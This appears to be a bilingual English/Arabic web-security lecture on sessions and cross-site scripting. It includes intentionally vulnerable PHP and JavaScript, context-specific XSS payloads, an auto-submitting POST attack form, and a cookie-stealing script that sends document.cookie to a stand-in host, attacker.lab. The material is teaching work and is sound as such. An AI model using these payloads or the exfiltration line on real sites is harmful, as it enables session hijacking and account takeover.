+<p dir="auto">A <strong>session</strong> is the <strong>server-side record</strong> that represents a logged-in user. After you log in, the server creates a session (user id, role, etc.), stores it, and gives the browser a random <strong>Session ID</strong> inside a cookie. On every request the server reads that ID and finds <em>who you are</em>.</p>
+<p dir="auto">الـ <strong>Session</strong> هي "ملف المستخدم" اللي السيرفر بيحتفظ بيه عنده بعد ما تعمل Login (مين أنت، صلاحياتك إيه). والسيرفر بيدي المتصفح <strong>Session ID</strong> عشوائي جوه Cookie. في كل request السيرفر بياخد الـ ID ده ويعرف أنت مين.</p>
+<h3 data-heading="Cookie vs Session" dir="auto">Cookie vs Session</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th align="left">Aspect</th>
+<th align="left">Cookie</th>
+<th align="left">Session</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left"><strong>Stored where?</strong></td>
+<td align="left">In the <strong>browser</strong> (client)</td>
+<td align="left">On the <strong>server</strong></td>
+</tr>
+<tr>
+<td align="left"><strong>Contains</strong></td>
+<td align="left">Small data, e.g. the Session ID</td>
+<td align="left">User data (id, role, cart...)</td>
+</tr>
+<tr>
+<td align="left"><strong>Trust level</strong></td>
+<td align="left">Can be read/modified by the user</td>
+<td align="left">Controlled by the server</td>
+</tr>
+<tr>
+<td align="left"><strong>بالعربي</strong></td>
+<td align="left">بتتخزن عند المتصفح</td>
+<td align="left">بتتخزن عند السيرفر</td>
+</tr>
+</tbody>
+</table></div>
+<blockquote dir="auto">
+<p><strong>Why does this matter for security?</strong> <strong>Whoever holds the Session ID cookie = IS the user</strong> (Session Hijacking). Stealing the cookie = account takeover without knowing the password.</p>
+<p><strong>ليه ده مهم أمنياً؟</strong> اللي معاه الـ Session ID <strong>هو</strong> المستخدم نفسه. لو سرقت الكوكي تقدر تدخل على الحساب من غير ما تعرف الباسورد. وده بالظبط اللي XSS بيعمله.</p>
+</blockquote>
+<hr>
+<h2 data-heading="A3- What is XSS? (Quick Concept)" dir="auto">A3- What is XSS? (Quick Concept)</h2>
+<p dir="auto"><strong>Cross-Site Scripting (XSS)</strong> happens when a web application takes <strong>user-controlled input</strong> and puts it into a page <strong>without proper validation/encoding</strong>, so the browser treats that input as <strong>executable JavaScript</strong> instead of plain text. The script runs <strong>in the victim's browser</strong>, under the <strong>origin of the vulnerable site</strong>.</p>
+<p dir="auto">ثغرة <strong>XSS</strong> بتحصل لما الموقع ياخد مدخلات من المستخدم ويحطها في الصفحة <strong>من غير فلترة أو Encoding</strong>، فالمتصفح يفتكرها كود JavaScript ويشغله بدل ما يعرضها كنص. الكود بيشتغل <strong>في متصفح الضحية</strong> وبصلاحيات الموقع المصاب نفسه.</p>
+<h3 data-heading="Why is it dangerous?" dir="auto">Why is it dangerous?</h3>
+<p dir="auto">Because the script runs inside the trusted site's context (same-origin), it can:</p>
+<ul>
+<li dir="auto">Steal <strong>cookies / session tokens</strong> (if not <code>HttpOnly</code>) → account takeover</li>
+<li dir="auto">Perform <strong>actions as the victim</strong> (change email, post, transfer...)</li>
+<li dir="auto">Read page content, <strong>keylog</strong>, show fake login forms (phishing inside the real site)</li>
+<li dir="auto"><strong>Redirect</strong> the victim to a malicious site</li>
+</ul>
+<p dir="auto">عشان الكود شغال "من جوه" الموقع الموثوق، يقدر: يسرق الكوكيز، ينفذ أي أكشن بدل الضحية، يقرا محتوى الصفحة، يسجل اللي بيتكتب (Keylogger)، يعرض فورم Login مزيف، أو يحول الضحية لموقع خبيث.</p>
+<h3 data-heading="Simple vulnerable code (PHP)" dir="auto">Simple vulnerable code (PHP)</h3>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token php language-php"><span class="token delimiter important">&lt;?php</span>
+<span class="token comment">// Vulnerable: user input printed directly into HTML</span>
+<span class="token keyword">echo</span> <span class="token string double-quoted-string">"Hello "</span> <span class="token operator">.</span> <span class="token global">$_GET</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'name'</span><span class="token punctuation">]</span><span class="token punctuation">;</span>
+<span class="token delimiter important">?&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">Request: <code>/hello.php?name=&lt;script&gt;alert(1)&lt;/script&gt;</code> The server returns <code>Hello &lt;script&gt;alert(1)&lt;/script&gt;</code> → the browser <strong>executes</strong> it.</p>
+<p dir="auto">الـ input اتحط في الـ HTML زي ما هو، فالمتصفح شاف <code>&lt;script&gt;</code> وشغله.</p>
+<h3 data-heading="The 3 types of XSS" dir="auto">The 3 types of XSS</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Type</th>
+<th>Where is the payload?</th>
+<th>Who is hit?</th>
+<th>بالعربي</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Reflected</strong></td>
+<td>In the <strong>request</strong> (URL/parameter), reflected right back in the response</td>
+<td>Only the user who <strong>clicks the crafted link</strong></td>
+<td>الـ payload في الـ URL ومبيتخزنش</td>
+</tr>
+<tr>
+<td><strong>Stored</strong> (Persistent)</td>
+<td><strong>Saved</strong> on the server (DB) and shown to every visitor</td>
+<td><strong>Everyone</strong> who views the page</td>
+<td>الـ payload بيتخزن في الـ Database</td>
+</tr>
+<tr>
+<td><strong>DOM-based</strong></td>
+<td>Handled entirely by <strong>client-side JS</strong> (never needs the server to reflect it)</td>
+<td>Users who open the crafted link</td>
+<td>المشكلة في كود الـ JavaScript نفسه عند العميل</td>
+</tr>
+</tbody>
+</table></div>
+<hr>
+<h2 data-heading="A4- Reflected XSS (In Depth)" dir="auto">A4- Reflected XSS (In Depth)</h2>
+<h3 data-heading="Definition" dir="auto">Definition</h3>
+<p dir="auto"><strong>Reflected XSS</strong> (a.k.a. <em>Non-Persistent</em>) occurs when the application receives data in an HTTP request (query string, form field, header) and <strong>includes that data in the immediate response</strong> in an unsafe way. The malicious script is <strong>not stored</strong> anywhere: it travels inside the request and is "reflected" off the server back to the victim's browser.</p>
+<p dir="auto"><strong>Reflected XSS</strong> (أو Non-Persistent) بتحصل لما الموقع يستقبل داتا في الـ request (Parameter في الـ URL مثلاً) ويرجّعها <strong>فوراً</strong> في الـ response بطريقة مش آمنة. الـ script <strong>مش متخزن</strong> في أي مكان، هو بيسافر جوه الـ request وبيرجع من السيرفر لمتصفح الضحية، زي الصدى (Echo).</p>
+<h3 data-heading="Attack flow, step by step" dir="auto">Attack flow, step by step</h3>
+<ol>
+<li dir="auto">The attacker <strong>finds a parameter</strong> that is reflected in the page (search box, error message, <code>?name=</code>, <code>?q=</code>...).</li>
+<li dir="auto">The attacker <strong>crafts a malicious URL</strong> containing the JavaScript payload.</li>
+<li dir="auto">The attacker <strong>delivers the link</strong> to the victim (email, chat, social media, shortened URL, QR code).</li>
+<li dir="auto">The victim <strong>clicks</strong> the link; the browser sends the request to the legitimate site.</li>
+<li dir="auto">The server <strong>reflects</strong> the payload inside the HTML response.</li>
+<li dir="auto">The victim's browser <strong>executes</strong> the script under the site's origin.</li>
+<li dir="auto">The script <strong>does the damage</strong> (steals the cookie, performs actions, redirects...).</li>
+</ol>
+<p dir="auto"><strong>الخطوات بالعربي:</strong></p>
+<ol>
+<li dir="auto">المهاجم يدور على Parameter بيتعكس في الصفحة (بحث، رسالة خطأ، <code>?name=</code>...).</li>
+<li dir="auto">يعمل URL فيه الـ payload.</li>
+<li dir="auto">يبعت اللينك للضحية (إيميل، شات، سوشيال ميديا، لينك مختصر).</li>
+<li dir="auto">الضحية تدوس على اللينك، والمتصفح يبعت الـ request للموقع الأصلي.</li>
+<li dir="auto">السيرفر يرجّع الـ payload جوه الـ HTML.</li>
+<li dir="auto">متصفح الضحية يشغل الـ script بصلاحيات الموقع.</li>
+<li dir="auto">الـ script يعمل الضرر (سرقة كوكي، تنفيذ أكشن، تحويل...).</li>
+</ol>
+<h3 data-heading="Vulnerable code example" dir="auto">Vulnerable code example</h3>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token php language-php"><span class="token delimiter important">&lt;?php</span>
+<span class="token comment">// search.php</span>
+<span class="token variable">$q</span> <span class="token operator">=</span> <span class="token global">$_GET</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'q'</span><span class="token punctuation">]</span><span class="token punctuation">;</span>
+<span class="token keyword">echo</span> <span class="token string double-quoted-string">"&lt;h2&gt;Results for: <span class="token interpolation"><span class="token variable">$q</span></span>&lt;/h2&gt;"</span><span class="token punctuation">;</span>   <span class="token comment">// &lt;-- no encoding!</span>
+<span class="token delimiter important">?&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">Normal request: <code>search.php?q=laptop</code> → <code>&lt;h2&gt;Results for: laptop&lt;/h2&gt;</code></p>
+<p dir="auto">Malicious request: <code>search.php?q=&lt;script&gt;alert(document.domain)&lt;/script&gt;</code> → <code>&lt;h2&gt;Results for: &lt;script&gt;alert(document.domain)&lt;/script&gt;&lt;/h2&gt;</code> → <strong>script runs</strong>.</p>
+<h3 data-heading="Where does the input land? (Injection Context)" dir="auto">Where does the input land? (Injection Context)</h3>
+<p dir="auto">The payload you need <strong>depends on where</strong> your input is reflected. This is the most important skill in XSS.</p>
+<p dir="auto">اللي بيفرق في الـ payload هو <strong>مكان</strong> ظهور الـ input في الـ HTML. دي أهم مهارة في XSS: تقرا الـ source وتعرف أنت جوه إيه.</p>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Context</th>
+<th>Reflected as</th>
+<th>Payload idea</th>
+<th>الشرح</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>HTML body</strong></td>
+<td><code>&lt;p&gt;INPUT&lt;/p&gt;</code></td>
+<td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code> or <code>&lt;img src=x onerror=alert(1)&gt;</code></td>
+<td>تحط tag جديد مباشرة</td>
+</tr>
+<tr>
+<td><strong>Inside an attribute</strong></td>
+<td><code>&lt;input value="INPUT"&gt;</code></td>
+<td><code>" onfocus=alert(1) autofocus x="</code></td>
+<td>تقفل الـ quote وتزود event handler</td>
+</tr>
+<tr>
+<td><strong>Inside a JS string</strong></td>
+<td><code>var x = 'INPUT';</code></td>
+<td><code>';alert(1);//</code></td>
+<td>تقفل الـ string وتكمل كود</td>
+</tr>
+<tr>
+<td><strong>Inside <code>href</code>/<code>src</code></strong></td>
+<td><code>&lt;a href="INPUT"&gt;</code></td>
+<td><code>javascript:alert(1)</code></td>
+<td>تستخدم <code>javascript:</code> scheme</td>
+</tr>
+<tr>
+<td><strong>Inside a tag like <code>&lt;title&gt;</code>/<code>&lt;textarea&gt;</code></strong></td>
+<td><code>&lt;textarea&gt;INPUT&lt;/textarea&gt;</code></td>
+<td><code>&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+<td>تقفل الـ tag الأول</td>
+</tr>
+</tbody>
+</table></div>
+<h3 data-heading="Testing methodology" dir="auto">Testing methodology</h3>
+<ol>
+<li dir="auto"><strong>Find reflection:</strong> submit a unique harmless string like <code>zx123yq</code> and search for it in the response (View Source / DevTools).</li>
+<li dir="auto"><strong>Identify the context</strong> (HTML? attribute? JS?).</li>
+<li dir="auto"><strong>Test special characters:</strong> <code>&lt; &gt; " ' /</code> and see which ones come back <strong>un-encoded</strong>.</li>
+<li dir="auto"><strong>Build a payload</strong> that fits the context and <strong>proof it</strong> with <code>alert(document.domain)</code>.</li>
+<li dir="auto">If filtered, try <strong>bypasses</strong> (different tags, events, encodings, case changes).</li>
+</ol>
+<p dir="auto">بالعربي: (1) ابعت كلمة مميزة زي <code>zx123yq</code> وشوفها راجعة فين. (2) حدد الـ Context. (3) جرب الرموز الخاصة <code>&lt; &gt; " '</code> وشوف مين منهم راجع من غير Encoding. (4) ابني payload مناسب وأثبت بـ <code>alert(document.domain)</code>. (5) لو فيه فلتر جرب Bypasses.</p>
+<h3 data-heading="Impact" dir="auto">Impact</h3>
+<ul>
+<li dir="auto">Session hijacking (cookie theft) when cookies are not <code>HttpOnly</code></li>
+<li dir="auto">Phishing via fake forms injected in a <em>trusted</em> domain</li>
+<li dir="auto">Performing authenticated actions (change password/email)</li>
+<li dir="auto">Limitation: the victim <strong>must click</strong> the crafted link (needs social engineering)</li>
+</ul>
+<p dir="auto"><strong>التأثير:</strong> سرقة Session، Phishing من جوه دومين موثوق، تنفيذ أكشن بصلاحيات الضحية. <strong>العيب بالنسبة للمهاجم:</strong> لازم الضحية <strong>تدوس</strong> على اللينك بنفسها.</p>
+<h3 data-heading="Real-world note: POST-based Reflected XSS" dir="auto">Real-world note: POST-based Reflected XSS</h3>
+<p dir="auto">Reflected XSS is not limited to GET. If the vulnerable parameter is sent via <strong>POST</strong>, the attacker hosts a page with an <strong>auto-submitting form</strong> pointing to the target.</p>
+<p dir="auto">مش بس GET! لو الـ Parameter بيتبعت بـ POST، المهاجم بيعمل صفحة فيها فورم بيتبعت أوتوماتيك للموقع المستهدف.</p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>form</span> <span class="token attr-name">action</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>https://target.lab/search<span class="token punctuation">"</span></span> <span class="token attr-name">method</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>POST<span class="token punctuation">"</span></span> <span class="token attr-name">id</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>f<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>q<span class="token punctuation">"</span></span> <span class="token attr-name">value</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>&lt;script&gt;alert(document.domain)&lt;/script&gt;<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>form</span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript"><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token method function property-access">getElementById</span><span class="token punctuation">(</span><span class="token string">'f'</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token method function property-access">submit</span><span class="token punctuation">(</span><span class="token punctuation">)</span></span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<hr>
+<h2 data-heading="A5- Stored XSS (In Depth)" dir="auto">A5- Stored XSS (In Depth)</h2>
+<h3 data-heading="Definition" dir="auto">Definition</h3>
+<p dir="auto"><strong>Stored XSS</strong> (a.k.a. <em>Persistent</em> or <em>Type-II</em>) occurs when the application <strong>saves</strong> attacker-supplied data (in a database, file, log, etc.) and later <strong>serves it to other users</strong> without proper encoding. The payload is permanently planted: the attacker submits it <strong>once</strong>, and it fires <strong>every time</strong> someone views the affected page.</p>
+<p dir="auto"><strong>Stored XSS</strong> (أو Persistent) بتحصل لما الموقع <strong>يخزن</strong> الداتا اللي دخلها المهاجم (في Database مثلاً) وبعدين <strong>يعرضها لمستخدمين تانيين</strong> من غير Encoding. المهاجم بيحط الـ payload <strong>مرة واحدة</strong> وبيشتغل <strong>كل مرة</strong> حد يفتح الصفحة.</p>
+<h3 data-heading="Why it is considered MORE dangerous than Reflected" dir="auto">Why it is considered MORE dangerous than Reflected</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th align="left">Aspect</th>
+<th align="left">Reflected XSS</th>
+<th align="left">Stored XSS</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left"><strong>Needs victim to click a crafted link?</strong></td>
+<td align="left"><strong>Yes</strong></td>
+<td align="left"><strong>No</strong> — just visit the normal page</td>
+</tr>
+<tr>
+<td align="left"><strong>Number of victims</strong></td>
+<td align="left">One per delivered link</td>
+<td align="left"><strong>Every visitor</strong> (can be thousands)</td>
+</tr>
+<tr>
+<td align="left"><strong>Persistence</strong></td>
+<td align="left">None</td>
+<td align="left">Stays until removed from DB</td>
+</tr>
+<tr>
+<td align="left"><strong>Can hit admins?</strong></td>
+<td align="left">Only if tricked</td>
+<td align="left">Often — admins review comments/tickets/logs</td>
+</tr>
+<tr>
+<td align="left"><strong>بالعربي</strong></td>
+<td align="left">لازم الضحية تدوس لينك</td>
+<td align="left">الضحية بتفتح صفحة عادية جداً وتتصاب</td>
+</tr>
+</tbody>
+</table></div>
+<h3 data-heading="Common injection points" dir="auto">Common injection points</h3>
+<ul>
+<li dir="auto">Comments, forum posts, reviews, guestbooks</li>
+<li dir="auto"><strong>Profile fields</strong> (name, bio, avatar URL, signature)</li>
+<li dir="auto"><strong>Support tickets / contact forms</strong> (displayed to admins in a dashboard → <em>blind</em> stored XSS)</li>
+<li dir="auto">Chat messages, usernames, file names</li>
+<li dir="auto">HTTP headers logged and viewed later (<code>User-Agent</code>, <code>Referer</code>)</li>
+</ul>
+<p dir="auto">أماكن الحقن: التعليقات، البروفايل (الاسم/البايو)، <strong>تذاكر الدعم</strong> (بتظهر للأدمن)، الشات، أسماء الملفات، وحتى الـ Headers اللي بتتسجل في Logs وبتتعرض بعدين.</p>
+<h3 data-heading="Attack flow, step by step" dir="auto">Attack flow, step by step</h3>
+<ol>
+<li dir="auto">Attacker finds an input that is <strong>stored and later displayed</strong> (e.g., a comment box).</li>
+<li dir="auto">Attacker submits the <strong>payload</strong> as the content.</li>
+<li dir="auto">The server <strong>stores</strong> it in the database without sanitizing.</li>
+<li dir="auto">A victim (user or admin) <strong>opens the page</strong> that displays that data.</li>
+<li dir="auto">The server sends the payload as part of the HTML; the browser <strong>executes</strong> it.</li>
+<li dir="auto">The script runs in the victim's session → <strong>steals data / acts as the victim</strong>.</li>
+</ol>
+<p dir="auto"><strong>بالعربي:</strong> (1) تلاقي input بيتخزن وبيتعرض. (2) تبعت الـ payload كمحتوى. (3) السيرفر يخزنه من غير تنضيف. (4) الضحية تفتح الصفحة. (5) السيرفر يبعت الـ payload جوه الـ HTML والمتصفح يشغله. (6) الكود يشتغل بـ Session الضحية.</p>
+<h3 data-heading="Vulnerable code example" dir="auto">Vulnerable code example</h3>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token php language-php"><span class="token delimiter important">&lt;?php</span>
+<span class="token comment">// save comment</span>
+<span class="token variable">$stmt</span> <span class="token operator">=</span> <span class="token variable">$pdo</span><span class="token operator">-&gt;</span><span class="token function">prepare</span><span class="token punctuation">(</span><span class="token string double-quoted-string">"INSERT INTO comments(author, body) VALUES (?, ?)"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token variable">$stmt</span><span class="token operator">-&gt;</span><span class="token function">execute</span><span class="token punctuation">(</span><span class="token punctuation">[</span><span class="token global">$_POST</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'author'</span><span class="token punctuation">]</span><span class="token punctuation">,</span> <span class="token global">$_POST</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'body'</span><span class="token punctuation">]</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">;</span>   <span class="token comment">// stored AS-IS</span>
+
+<span class="token comment">// display comments</span>
+<span class="token keyword">foreach</span> <span class="token punctuation">(</span><span class="token variable">$pdo</span><span class="token operator">-&gt;</span><span class="token function">query</span><span class="token punctuation">(</span><span class="token string double-quoted-string">"SELECT * FROM comments"</span><span class="token punctuation">)</span> <span class="token keyword">as</span> <span class="token variable">$row</span><span class="token punctuation">)</span> <span class="token punctuation">{</span>
+    <span class="token keyword">echo</span> <span class="token string double-quoted-string">"&lt;div class='c'&gt;&lt;b&gt;<span class="token interpolation"><span class="token punctuation">{</span><span class="token variable">$row</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'author'</span><span class="token punctuation">]</span><span class="token punctuation">}</span></span>&lt;/b&gt;: <span class="token interpolation"><span class="token punctuation">{</span><span class="token variable">$row</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'body'</span><span class="token punctuation">]</span><span class="token punctuation">}</span></span>&lt;/div&gt;"</span><span class="token punctuation">;</span>  <span class="token comment">// &lt;-- no encoding on OUTPUT</span>
+<span class="token punctuation">}</span>
+<span class="token delimiter important">?&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<blockquote dir="auto">
+<p><strong>Key lesson:</strong> Using prepared statements stops <strong>SQL injection</strong>, but it does <strong>NOT</strong> stop XSS. XSS is fixed by <strong>encoding on output</strong>, not by safe storage.</p>
+<p><strong>درس مهم:</strong> الـ Prepared Statements بتحميك من SQL Injection بس <strong>مش</strong> من XSS. حل XSS هو الـ <strong>Output Encoding</strong> وقت العرض.</p>
+</blockquote>
+<h3 data-heading="Special cases" dir="auto">Special cases</h3>
+<ul>
+<li dir="auto"><strong>Blind Stored XSS:</strong> you can't see where the payload fires (e.g., admin panel). You use a payload that <strong>calls back to your server</strong> when executed, to prove it ran.<br>
+</li>
+<li dir="auto"><strong>Self-XSS:</strong> payload only fires for the attacker's own account (low impact unless chained with CSRF/login CSRF).<br>
+</li>
+<li dir="auto"><strong>Stored in non-obvious places:</strong> SVG upload, filename, email subject, PDF metadata.<br>
+</li>
+<li dir="auto"><strong>Blind Stored XSS:</strong> مش شايف الـ payload بيشتغل فين (مثلاً في لوحة الأدمن)، فبتستخدم payload بيعمل Callback لسيرفرك يثبت إنه اشتغل.<br>
+</li>
+<li dir="auto"><strong>Self-XSS:</strong> بيشتغل على حسابك أنت بس (تأثيره ضعيف إلا لو اتربط بـ CSRF).<br>
+</li>
+</ul>
+<hr>
+<h2 data-heading="A6- DOM-Based XSS (Very Short)" dir="auto">A6- DOM-Based XSS (Very Short)</h2>
+<p dir="auto">In <strong>DOM XSS</strong>, the vulnerability is in the <strong>client-side JavaScript</strong>: it reads attacker-controlled data (a <em>source</em>, e.g. <code>location.hash</code>) and writes it into a dangerous <em>sink</em> (e.g. <code>innerHTML</code>, <code>document.write</code>, <code>eval</code>). The server may never see the payload at all.</p>
+<p dir="auto">في <strong>DOM XSS</strong> المشكلة في كود الـ JavaScript اللي في الصفحة نفسها: بياخد داتا من <em>source</em> (زي <code>location.hash</code>) ويكتبها في <em>sink</em> خطر (زي <code>innerHTML</code>). ممكن السيرفر مايشوفش الـ payload خالص. <strong>مش موضوع محاضرة النهارده.</strong></p>
+<pre class="language-javascript"><code class="language-javascript is-loaded"><span class="token comment">// Vulnerable</span>
+<span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token method function property-access">getElementById</span><span class="token punctuation">(</span><span class="token string">"out"</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token property-access">innerHTML</span> <span class="token operator">=</span> <span class="token dom variable">location</span><span class="token punctuation">.</span><span class="token property-access">hash</span><span class="token punctuation">.</span><span class="token method function property-access">substring</span><span class="token punctuation">(</span><span class="token number">1</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<hr>
+<h2 data-heading="A7- Quick Exploitation Concepts" dir="auto">A7- Quick Exploitation Concepts</h2>
+<blockquote dir="auto">
+<p>Goal of this section: understand <strong>what an attacker can do</strong> so you appreciate the defense. Use only in labs. الهدف: تفهم المهاجم بيعمل إيه علشان تقدّر الدفاع. في الـ Labs بس.</p>
+</blockquote>
+<h3 data-heading="Step 1 — Proof of Concept (PoC)" dir="auto">Step 1 — Proof of Concept (PoC)</h3>
+<p dir="auto">Always start harmless. This proves JavaScript execution <strong>and</strong> shows which origin it runs on.</p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript"><span class="token function">alert</span><span class="token punctuation">(</span><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token property-access">domain</span><span class="token punctuation">)</span></span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>img</span> <span class="token attr-name">src</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span>x</span> <span class="token special-attr"><span class="token attr-name">onerror</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token value javascript language-javascript"><span class="token function">alert</span><span class="token punctuation">(</span><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token property-access">domain</span><span class="token punctuation">)</span></span></span></span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>svg</span> <span class="token special-attr"><span class="token attr-name">onload</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token value javascript language-javascript"><span class="token function">alert</span><span class="token punctuation">(</span><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token property-access">domain</span><span class="token punctuation">)</span></span></span></span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto"><strong>ليه <code>document.domain</code> مش <code>1</code>؟</strong> لأنه بيثبت إن الكود شغال على دومين الموقع الأصلي مش جوه iframe معزول.</p>
+<h3 data-heading="Step 2 — Cookie theft (when no `HttpOnly`)" dir="auto">Step 2 — Cookie theft (when no <code>HttpOnly</code>)</h3>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript">
+  <span class="token keyword">new</span> <span class="token class-name">Image</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token property-access">src</span> <span class="token operator">=</span> <span class="token string">"https://attacker.lab/collect?c="</span> <span class="token operator">+</span> <span class="token function">encodeURIComponent</span><span class="token punctuation">(</span><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token property-access">cookie</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+</span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">الكود بيبعت الكوكيز لسيرفر المهاجم في صورة وهمية. المهاجم بياخد الـ Session ID ويحطه في متصفحه فيبقى داخل بحساب الضحية.</p>
+<h3 data-heading="Step 3 — Actions as the victim (works even WITH `HttpOnly`)" dir="auto">Step 3 — Actions as the victim (works even WITH <code>HttpOnly</code>)</h3>
+<p dir="auto">If the cookie is <code>HttpOnly</code>, the script <strong>cannot read</strong> it, but it can still <strong>send requests</strong> and the browser attaches the cookie automatically.</p>
+<p dir="auto">حتى لو الكوكي <code>HttpOnly</code> الـ script مش هيقراها، لكن يقدر <strong>يبعت requests</strong> باسم الضحية والمتصفح هيضيف الكوكي لوحده.</p>
